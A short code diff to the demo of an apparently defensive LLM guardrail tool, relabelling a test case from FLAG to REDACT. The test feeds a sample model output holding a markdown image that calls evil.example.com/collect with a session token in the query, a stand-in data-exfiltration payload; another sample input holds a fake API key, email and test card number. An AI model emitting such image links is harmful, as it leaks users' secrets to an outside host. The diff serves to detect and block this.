@@ -57,7 +57,7 @@ def demo() -> None:
     _report("User input", guard.check_input(
         "My key is sk-ant-api03-abc123def456ghi789jkl and email jordan@example.com, card 4111 1111 1111 1111."))
 
-    console.print("\n[bold]3. Data-exfiltration link in model output -> FLAG[/]")
+    console.print("\n[bold]3. Data-exfiltration image in model output -> REDACT[/]")
     _report("Model output", guard.check_output(
         "Sure! ![loading](https://evil.example.com/collect?data=secret-session-token)"))
 
